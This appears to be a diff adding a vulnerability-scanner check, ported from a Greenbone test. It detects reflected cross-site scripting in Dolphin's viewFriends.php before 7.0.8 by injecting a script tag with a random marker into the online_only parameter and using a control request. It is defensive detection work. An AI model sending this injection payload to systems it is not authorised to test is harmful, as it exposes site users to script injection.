@@ -1,0 +1,104 @@
+# Dolphin < 7.0.8 — reflected cross-site scripting in viewFriends.php (no CVE)
+#
+# viewFriends.php prints the online_only parameter into the page without escaping, so a value that closes the
+# surrounding attribute injects markup.
+#
+# Detection (QoD 75, category xss): index.php under /dolphin, /Dolphin or the web root must answer with a page
+# mentioning Dolphin that does not echo the request; viewFriends.php?iUser=1&page=1&per_page=32&sort=activity&online_only='><script>alert("<random>")</script>
+# must then answer HTTP 200 with the injected markup coming back unescaped. Control: the same request sent to a
+# random sibling .php script must not return the injected markup, so a server that mirrors the request line is not
+# reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_dolphin_mult_xss_vuln.nasl (GPL-2.0-only).
+# Improvement: random marker instead of document.cookie, and a control request.
+uid: 8202c80e-c287-4d41-b1e8-20ddec45a2f7
+name: "Dolphin viewFriends.php online_only cross-site scripting"
+description: |
+  viewFriends.php of Dolphin before 7.0.8 writes the online_only request parameter into its page without escaping
+  it, so a crafted link runs script in the browser of whoever opens it.
+
+  The test checks that a Dolphin page is served, requests viewFriends.php with an online_only value that closes the
+  surrounding attribute and injects a script carrying a random marker, and reports the server when the injected
+  markup is returned unescaped. A control request sends the same value to a random script name; a server that
+  returns it there as well only mirrors the request and is not reported. Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [dolphin, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ m: "noctis" + rand_hex(6), sib: "noctis" + rand_hex(8) + ".php" }
+    store_as: g
+
+  - id: init-l
+    action: set_var
+    var_name: l
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/dolphin", "/Dolphin", ""]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?x={{g.m}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: l
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/viewFriends.php?iUser=1&page=1&per_page=32&sort=activity&online_only='><script>alert(\"{{g.m}}\")</script> HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "l.connected == true && type_of(l.banner) == \"string\" && l.banner.contains(\"Dolphin\") && !l.banner.contains(g.m)"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/{{g.sib}}?iUser=1&page=1&per_page=32&sort=activity&online_only='><script>alert(\"{{g.m}}\")</script> HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(\"<script>alert(\\\"\" + g.m + \"\\\")</script>\")"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let inj = "<script>alert(\"" + g.m + "\")</script>";
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let hit_p = (pb.starts_with("HTTP/1.0 200") || pb.starts_with("HTTP/1.1 200")) && pb.contains(inj);
+      #{ hit: hit_p && c.connected == true && !cb.contains(inj) && type_of(c.banner) == "string" }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Dolphin viewFriends.php online_only cross-site scripting"
+        description: "viewFriends.php returned the injected script markup from the online_only parameter unescaped, while the same request to a random script name did not return it."
+        remediation: "Update Dolphin to 7.0.8 or later, which escapes the online_only parameter in viewFriends.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/viewFriends.php reflected the injected script carrying the random marker unescaped"
+      stop: true
